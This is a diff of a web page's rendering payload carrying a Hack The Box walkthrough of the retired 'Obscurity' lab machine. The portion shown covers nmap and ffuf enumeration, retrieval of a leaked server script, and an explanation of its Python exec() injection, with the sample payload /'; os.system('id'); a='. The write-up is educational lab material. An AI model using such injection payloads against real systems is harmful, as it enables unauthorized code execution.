@@ -1,11 +1,11 @@
 2:"$Sreact.fragment"
 3:I[7121,[],""]
 4:I[4581,[],""]
-b:"static/chunks/500-fc3b64d9ff4a32a7.js"
-c:"static/chunks/app/writing/%5Bslug%5D/page-e25781ce782603f2.js"
-d:I[8500,["500","$b","851","$c"],""]
+b:"static/chunks/756-2961afd2408d2d90.js"
+c:"static/chunks/app/writing/%5Bslug%5D/page-2e96565c57eeecec.js"
+d:I[1704,["756","$b","851","$c"],"SiteLink"]
 e:"MobileNavigation"
-f:I[7549,["500","$b","851","$c"],"$e"]
+f:I[7549,["756","$b","851","$c"],"$e"]
 1a:"ViewportBoundary"
 1b:I[484,[],"$1a"]
 1c:"MetadataBoundary"
@@ -14,20 +14,21 @@ f:I[7549,["500","$b","851","$c"],"$e"]
 6:X
 6:C
 7:X
-a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","/research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","/writing",{"href":"/writing","prefetch":false,"aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","prefetch":false,"children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","prefetch":false,"children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":"Hack The Box: Obscurity Walkthrough"}],["$","p",null,{"className":"article-dek","children":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and argument injection in his sudoed BetterSSH script selected root as the execution user."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Obscurity"}],["$","small",null,{"children":"Linux · Medium"}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:28:32.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
+a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$","header",null,{"className":"site-header","children":[["$","div",null,{"className":"shell header-inner","children":[["$","$Ld",null,{"className":"brand","href":"/","aria-label":"CyberKareem home","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","nav",null,{"className":"desktop-nav","aria-label":"Primary navigation","children":[["$","$Ld","/projects",{"href":"/projects","children":"Projects"}],["$","$Ld","/research",{"href":"/research","children":"Research"}],["$","$Ld","/writing",{"href":"/writing","aria-current":"page","children":"Writing"}],["$","$Ld","/services",{"href":"/services","children":"Services"}]]}],["$","a",null,{"className":"header-social","href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noopener noreferrer","children":["LinkedIn ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","$Ld",null,{"className":"utility-link","href":"/contact#professional-enquiries","children":["Contact ",["$","span",null,{"aria-hidden":"true","children":"→"}]]}],["$","$Lf",null,{"items":[{"label":"Projects","href":"/projects"},{"label":"Research","href":"/research"},{"label":"Writing","href":"/writing"},{"label":"Services","href":"/services"},{"label":"Contact","href":"/contact"},{"label":"LinkedIn","href":"https://www.linkedin.com/in/cyberkareem/"}],"activePath":"/writing"}]]}],["$","progress",null,{"className":"article-reading-progress","max":100,"value":0,"aria-label":"Article reading progress"}]]}],["$","main",null,{"id":"main-content","tabIndex":-1,"className":"article-main","children":[["$","article",null,{"className":"writing-article","children":[["$","header",null,{"className":"article-hero shell","children":[["$","div",null,{"className":"article-hero-copy","children":[["$","nav",null,{"className":"article-breadcrumb","aria-label":"Breadcrumb","children":[["$","$Ld",null,{"href":"/writing","children":"Writing"}],["$","span",null,{"aria-hidden":"true","children":"/"}],["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":"Hack The Box"}]]}],["$","p",null,{"className":"page-eyebrow","children":"Hack The Box"}],["$","h1",null,{"children":[["$","span",null,{"className":"article-title-lead","children":"Hack The Box:"}],[" Obscurity Walkthrough"]]}],["$","p",null,{"className":"article-dek","children":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and argument injection in his sudoed BetterSSH script selected root as the execution user."}],["$","aside",null,{"className":"article-signal-deck article-record-summary article-record-summary-htb","data-article-signal-kind":"lab","aria-label":"Article summary","children":[null,[["$","div",null,{"className":"article-record-summary-heading","children":[["$","span",null,{"children":"Authorized retired lab"}],["$","strong",null,{"children":"Obscurity"}],["$","small",null,{"children":["Linux"," · ","Medium"]}]]}],["$","dl",null,{"children":[["$","div",null,{"children":[["$","dt",null,{"children":"Status"}],["$","dd",null,{"children":"Retired"}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Verified"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-07-12","children":"12 Jul 2026"}]}]]}],["$","div",null,{"children":[["$","dt",null,{"children":"Published"}],["$","dd",null,{"children":["$","time",null,{"dateTime":"2026-06-11T12:28:32.000Z","children":"11 Jun 2026"}]}]]}]]}],["$","div",null,{"className":"article-record-summary-source","children":[["$","span",null,{"children":["Abdullah Kareem",". This walkthrough covers an authorized lab. Use these techniques only on systems you own or are explicitly authorized to test."]}],"$L10"]}]],null,null]}]]}],"$L11"]}],"$L12","$L13"]}],"$L14"]}],"$L15","$L16"],["$L17"],"$L18"]}],"p":"$@19","v":null,"s":"$7"}}]]
 8:[["children",{"s":{"n":"slug","t":"d","k":"hackthebox-obscurity-walkthrough","s":[]},"h":65632,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@9","v":"$6","s":"$7"},"c":"$Qa"}]]
 1:[["children",{"s":"writing","h":131136,"d":{"r":["$","$2","c",{"children":[null,["$","$L3",null,{"parallelRouterKey":"children","template":["$","$L4",null,{}]}]]}],"p":"$@5","v":"$6","s":"$7"},"c":"$Q8"}]]
-0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Obscurity Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"index, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Obscurity Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Obscurity Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:28:32.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:28:32.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Obscurity Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password, and."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Obscurity Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L1f","$L20","$L21","$L22","$L23","$L24"]}]}],null]}],null]}],"p":"$@25","v":null,"s":"$7"}},"a":"$@26","u":"$@27","b":"ddC_RcSmY2laJBHPkFOkc"}
-28:"ArticleReadingGuide"
-29:I[8945,["500","$b","851","$c"],"$28"]
-2c:I[484,[],"OutletBoundary"]
-2e:I[6869,[],"IconMark"]
+0:{"t":{"t":{"s":"","h":131088,"c":"$Q1"},"h":{"r":["$","$2","h",{"children":[null,["$","$L1b",null,{"children":[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#131316"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]}],["$","$L1d",null,{"children":[["$","div",null,{"hidden":true,"children":["$","$1e",null,{"name":"Next.Metadata","children":[["$","title","0",{"children":"Hack The Box: Obscurity Walkthrough | CyberKareem"}],["$","meta","1",{"name":"description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password..."}],["$","meta","2",{"name":"application-name","content":"CyberKareem"}],["$","link","3",{"rel":"author","href":"https://cyberkareem.com"}],["$","meta","4",{"name":"author","content":"Abdullah Kareem"}],["$","link","5",{"rel":"manifest","href":"/site.webmanifest"}],["$","meta","6",{"name":"keywords","content":"CyberKareem,Abdullah Kareem,security researcher,penetration tester,CVE researcher,offensive security,responsible disclosure,web application penetration testing,API security assessment,mobile application security,cloud security review,AWS security assessment,Azure security assessment,Google Cloud security assessment,application security consulting,smart contract security review"}],["$","meta","7",{"name":"referrer","content":"strict-origin-when-cross-origin"}],["$","meta","8",{"name":"creator","content":"Abdullah Kareem"}],["$","meta","9",{"name":"publisher","content":"CyberKareem"}],["$","meta","10",{"name":"robots","content":"index, follow"}],["$","link","11",{"rel":"canonical","href":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}],["$","meta","12",{"property":"og:title","content":"Hack The Box: Obscurity Walkthrough"}],["$","meta","13",{"property":"og:description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password..."}],["$","meta","14",{"property":"og:url","content":"https://cyberkareem.com/writing/hackthebox-obscurity-walkthrough/"}],["$","meta","15",{"property":"og:site_name","content":"CyberKareem"}],["$","meta","16",{"property":"og:locale","content":"en_US"}],["$","meta","17",{"property":"og:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","18",{"property":"og:image:secure_url","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","19",{"property":"og:image:type","content":"image/png"}],["$","meta","20",{"property":"og:image:width","content":"1200"}],["$","meta","21",{"property":"og:image:height","content":"630"}],["$","meta","22",{"property":"og:image:alt","content":"Hack The Box: Obscurity Walkthrough | Hack The Box by CyberKareem"}],["$","meta","23",{"property":"og:type","content":"article"}],["$","meta","24",{"property":"article:published_time","content":"2026-06-11T12:28:32.000Z"}],["$","meta","25",{"property":"article:modified_time","content":"2026-06-11T12:28:32.000Z"}],["$","meta","26",{"property":"article:author","content":"https://cyberkareem.com"}],["$","meta","27",{"name":"twitter:card","content":"summary_large_image"}],["$","meta","28",{"name":"twitter:creator","content":"@CyberKareem"}],["$","meta","29",{"name":"twitter:title","content":"Hack The Box: Obscurity Walkthrough"}],["$","meta","30",{"name":"twitter:description","content":"A leaked custom web-server source file exposed Python exec injection for a www-data shell, a known-plaintext attack recovered Robert's password..."}],["$","meta","31",{"name":"twitter:image","content":"https://cyberkareem.com/social/v2/writing/hackthebox-obscurity-walkthrough.png"}],["$","meta","32",{"name":"twitter:image:alt","content":"Hack The Box: Obscurity Walkthrough | Hack The Box by CyberKareem"}],["$","meta","33",{"name":"twitter:image:width","content":"1200"}],["$","meta","34",{"name":"twitter:image:height","content":"630"}],"$L1f","$L20","$L21","$L22","$L23","$L24"]}]}],null]}],null]}],"p":"$@25","v":null,"s":"$7"}},"a":"$@26","u":"$@27","b":"NKzrcSzNK4fmrwwktyfg-"}
+28:I[1869,["756","$b","851","$c"],"Optional"]
+29:"ArticleReadingGuide"
+2a:I[8725,["756","$b","851","$c"],"$29"]
+2d:I[484,[],"OutletBoundary"]
+2f:I[6869,[],"IconMark"]
 :HL["/writing/covers/hackthebox-obscurity-walkthrough.webp","image",{"fetchPriority":"high"}]
-:HL["/_next/static/css/e41a53810bf6bdce.css","style"]
+:HL["/_next/static/css/096f4e30bf4f349c.css","style"]
 10:["$","a",null,{"href":"https://www.hackthebox.com/machines/obscurity","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]
 11:["$","figure",null,{"className":"article-cover article-cover-machine","children":[["$","div",null,{"className":"article-cover-art","children":["$","img",null,{"src":"/writing/covers/hackthebox-obscurity-walkthrough.webp","width":300,"height":300,"alt":"Hack The Box Obscurity machine avatar","loading":"eager","decoding":"async","fetchPriority":"high"}]}],["$","figcaption",null,{"children":[["$","span",null,{"children":"Official Obscurity machine artwork, used for identification. Hack The Box is not affiliated with CyberKareem."}],["$","a",null,{"href":"https://www.hackthebox.com/machines/obscurity","target":"_blank","rel":"nofollow noopener noreferrer","children":["Official Hack The Box machine page"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]
 12:["$","div",null,{"className":"article-rule"}]
-2a:T801e,<p><strong>Target IP:</strong> <code>10.129.227.178</code><br><strong>Attacker IP:</strong> <code>10.10.16.84</code><br><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux</p>
+2b:T9031,<p><strong>Target IP:</strong> <code>10.129.227.178</code><br><strong>Attacker IP:</strong> <code>10.10.16.84</code><br><strong>Difficulty:</strong> Medium<br><strong>OS:</strong> Linux</p>
 <hr>
 
 
@@ -45,16 +46,16 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <li><strong>Assume nothing is truly hidden.</strong> The devs think their "secret" directory is safe because it's not linked anywhere. We know better.</li>
 <li><strong>Source code is the ultimate target.</strong> If we can read the source code of a custom application, we can find vulnerabilities that black-box testing would never reveal.</li>
 <li><strong>Custom crypto is almost always broken.</strong> The box advertises an "unbreakable encryption algorithm." In the real world, custom cryptography is a strong indicator. Standard algorithms (AES, RSA, ChaCha20) are standard for a reason -- they've been tested by thousands of cryptographers.</li>
-<li><strong>Look for developer mistakes, not complex exploits.</strong> The <code>exec()</code> vulnerability we'll find is a basic Python mistake. The root escalation is a logic flaw in argument parsing. These aren't zero-days -- they're careless coding.</li>
+<li><strong>Look for developer mistakes, not complex exploits.</strong> The <code class="article-code-short">exec()</code> vulnerability we'll find is a basic Python mistake. The root escalation is a logic flaw in argument parsing. These aren't zero-days -- they're careless coding.</li>
 </ol>
 <hr>
 <h2 id="step-1-initial-reconnaissance-nmap">Step 1: Initial Reconnaissance (Nmap)</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 1"><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.178
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 1"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nmap -p- --min-rate 10000 10.129.227.178
 nmap -p 22,8080 -sC -sV -oA scans/nmap 10.129.227.178
 </code></pre>
 
-<p><strong>Reconnaissance is the foundation of every penetration test.</strong> You cannot attack what you don't know exists. The first command (<code>-p-</code>) scans all 65,535 TCP ports. The second (<code>-sC -sV</code>) runs default scripts and version detection on the open ports we found.</p>
+<p><strong>Reconnaissance is the foundation of every penetration test.</strong> You cannot attack what you don't know exists. The first command (<code class="article-code-short">-p-</code>) scans all 65,535 TCP ports. The second (<code class="article-code-short">-sC -sV</code>) runs default scripts and version detection on the open ports we found.</p>
 
 <p>We're asking: <em>"What services are running? What versions? What can I talk to?"</em></p>
 <ul>
@@ -69,7 +70,7 @@ nmap -p 22,8080 -sC -sV -oA scans/nmap 10.129.227.178
 <hr>
 <h2 id="step-2-web-enumeration">Step 2: Web Enumeration</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 2"><code class="language-bash" data-language="bash">curl http://10.129.227.178:8080
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 2"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl http://10.129.227.178:8080
 </code></pre>
 
 <p>Web applications are the most common attack surface. We need to understand what the application does, what technologies it uses, and whether it leaks any information.</p>
@@ -95,26 +96,26 @@ nmap -p 22,8080 -sC -sV -oA scans/nmap 10.129.227.178
 </ol>
 
 <blockquote>
-<p><strong>Developers often leak critical information in comments, notes, and error messages.</strong> read the full page content and view the page source. What looks like an internal note to a developer is a roadmap to an attacker.</p>
+<p><strong>Developers often leak critical information in comments, notes, and error messages.</strong> Read the full page content and view the page source. What looks like an internal note to a developer is a roadmap to an attacker.</p>
 </blockquote>
 <hr>
 <h2 id="step-3-discovering-the-secret-directory">Step 3: Discovering the Secret Directory</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 3"><code class="language-bash" data-language="bash">grep dev /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt &gt; dev_dirs
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 3"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">grep dev /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt &gt; dev_dirs
 ffuf -u http://10.129.227.178:8080/FUZZ/SuperSecureServer.py -w dev_dirs -c
 </code></pre>
 
 <p>We know the filename (<code>SuperSecureServer.py</code>) and we know it lives in a "secret development directory." We need to find the directory name. Since we can't guess it, we use <strong>brute-force discovery</strong> -- trying thousands of common directory names until one works.</p>
 <h3 id="why-ffuf-wfuzz-and-not-gobuster-dirsearch">Why ffuf/wfuzz and Not gobuster/dirsearch?</h3>
-<p>The writeups noted that <code>gobuster</code> failed against this custom server because the server sends malformed HTTP responses that crash Go's HTTP parser. <code>ffuf</code> and <code>wfuzz</code> are more tolerant of weird responses.</p>
+<p>The writeups noted that <code class="article-code-short">gobuster</code> failed against this custom server because the server sends malformed HTTP responses that crash Go's HTTP parser. <code class="article-code-short">ffuf</code> and <code class="article-code-short">wfuzz</code> are more tolerant of weird responses.</p>
 <h3 id="why-we-filtered-for-dev">Why We Filtered for "dev"</h3>
 <p>The hint said "development directory." Instead of brute-forcing 220,000 words, we intelligently filtered the wordlist to only entries containing "dev" -- reducing it to ~343 words. This is <strong>smart brute-forcing</strong>: using context clues to reduce the search space.</p>
 
 <p>We're thinking: <em>"The developers are lazy. They probably used a simple, obvious name like 'dev', 'develop', 'development', or 'devel'. Do not waste time on 'admin', 'backup', or 'test' when we have a strong hint."</em></p>
 <h3 id="what-we-found-2">What We Found</h3>
-<pre tabindex="0" aria-label="Code or terminal block 4"><code>develop                 [Status: 200, Size: 5892, Words: 1806, Lines: 171]
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 4"><span class="article-code-toolbar" data-language="text"></span><code>develop                 [Status: 200, Size: 5892, Words: 1806, Lines: 171]
 </code></pre>
-<p>The secret directory is <code>/develop</code>.</p>
+<p>The secret directory is <code class="article-code-short">/develop</code>.</p>
 
 <blockquote>
 <p><strong>Context-aware enumeration is faster than blind brute-forcing.</strong> If you have a hint, use it. A 343-wordlist scan takes seconds; a 220,000-wordlist scan takes minutes and might crash.</p>
@@ -122,7 +123,7 @@ ffuf -u http://10.129.227.178:8080/FUZZ/SuperSecureServer.py -w dev_dirs -c
 <hr>
 <h2 id="step-4-source-code-analysis">Step 4: Source Code Analysis</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 5"><code class="language-bash" data-language="bash">wget http://10.129.227.178:8080/develop/SuperSecureServer.py
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 5"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">wget http://10.129.227.178:8080/develop/SuperSecureServer.py
 cat SuperSecureServer.py
 </code></pre>
 
@@ -133,12 +134,12 @@ cat SuperSecureServer.py
 <ul>
 <li>Where does user input enter the system?</li>
 <li>Is that input sanitized, validated, or escaped?</li>
-<li>Does it reach any dangerous functions (<code>exec</code>, <code>eval</code>, <code>os.system</code>, <code>subprocess</code>, SQL queries, etc.)?</li>
+<li>Does it reach any dangerous functions (<code class="article-code-short">exec</code>, <code class="article-code-short">eval</code>, <code>os.system</code>, <code>subprocess</code>, SQL queries, etc.)?</li>
 <li>Are there any logic flaws or race conditions?</li>
 </ul>
 <h3 id="the-vulnerability">The Vulnerability</h3>
 <p>In the <code>serveDoc()</code> method, we find:</p>
-<pre tabindex="0" aria-label="python code or terminal block 6"><code class="language-python" data-language="python">def serveDoc(self, path, docRoot):
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 6"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">def serveDoc(self, path, docRoot):
     path = urllib.parse.unquote(path)
     try:
         info = "output = 'Document: {}'" # Keep the output for later debug
@@ -146,44 +147,44 @@ cat SuperSecureServer.py
 </code></pre>
 <p><strong>Break down why this is catastrophic:</strong></p>
 <ol>
-<li><strong><code>path</code> comes from the HTTP request URL.</strong> The user completely controls this.</li>
-<li><strong><code>urllib.parse.unquote(path)</code></strong> URL-decodes the path. This means <code>%20</code> becomes a space, <code>%27</code> becomes <code>'</code>, etc.</li>
+<li><strong><code class="article-code-short">path</code> comes from the HTTP request URL.</strong> The user completely controls this.</li>
+<li><strong><code>urllib.parse.unquote(path)</code></strong> URL-decodes the path. This means <code class="article-code-short">%20</code> becomes a space, <code class="article-code-short">%27</code> becomes <code class="article-code-short">'</code>, etc.</li>
 <li><strong><code>info.format(path)</code></strong> inserts the user-controlled path into a Python string.</li>
-<li><strong><code>exec()</code> executes that string as Python code.</strong></li>
+<li><strong><code class="article-code-short">exec()</code> executes that string as Python code.</strong></li>
 </ol>
 <h3 id="the-developer-s-mistake">The Developer's Mistake</h3>
 <p>The developer wanted to create a debug string like:</p>
-<pre tabindex="0" aria-label="python code or terminal block 7"><code class="language-python" data-language="python">output = 'Document: /index.html'
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 7"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">output = 'Document: /index.html'
 </code></pre>
-<p>But they used <code>exec()</code> instead of simple assignment. If a user sends:</p>
-<pre tabindex="0" aria-label="Code or terminal block 8"><code>/'; os.system('id'); a='
+<p>But they used <code class="article-code-short">exec()</code> instead of simple assignment. If a user sends:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 8"><span class="article-code-toolbar" data-language="text"></span><code>/'; os.system('id'); a='
 </code></pre>
 <p>The formatted string becomes:</p>
-<pre tabindex="0" aria-label="python code or terminal block 9"><code class="language-python" data-language="python">output = 'Document: '; os.system('id'); a=''
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 9"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">output = 'Document: '; os.system('id'); a=''
 </code></pre>
-<p>The <code>exec()</code> runs this as three separate Python statements:</p>
+<p>The <code class="article-code-short">exec()</code> runs this as three separate Python statements:</p>
 <ol>
 <li><code>output = 'Document: '</code> (harmless assignment)</li>
 <li><code>os.system('id')</code> (<strong>REMOTE CODE EXECUTION</strong>)</li>
-<li><code>a=''</code> (harmless assignment)</li>
+<li><code class="article-code-short">a=''</code> (harmless assignment)</li>
 </ol>
-<h3 id="why-os-is-available">Why <code>os</code> Is Available</h3>
+<h3 id="why-os-is-available">Why <code class="article-code-short">os</code> Is Available</h3>
 <p>Notice at the top of the file:</p>
-<pre tabindex="0" aria-label="python code or terminal block 10"><code class="language-python" data-language="python">import os
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 10"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">import os
 </code></pre>
-<p>Because <code>os</code> is already imported into the script's namespace, our injected code can use it directly without needing to import it ourselves.</p>
+<p>Because <code class="article-code-short">os</code> is already imported into the script's namespace, our injected code can use it directly without needing to import it ourselves.</p>
 
 <blockquote>
-<p><strong><code>exec()</code> and <code>eval()</code> with user input is always dangerous.</strong> There is virtually no safe way to use these functions with untrusted data. If you see <code>exec()</code>, <code>eval()</code>, or <code>pickle.loads()</code> in code that processes user input, you've probably found your vulnerability.</p>
+<p><strong><code class="article-code-short">exec()</code> and <code class="article-code-short">eval()</code> with user input is always dangerous.</strong> There is virtually no safe way to use these functions with untrusted data. If you see <code class="article-code-short">exec()</code>, <code class="article-code-short">eval()</code>, or <code>pickle.loads()</code> in code that processes user input, you've probably found your vulnerability.</p>
 </blockquote>
 <hr>
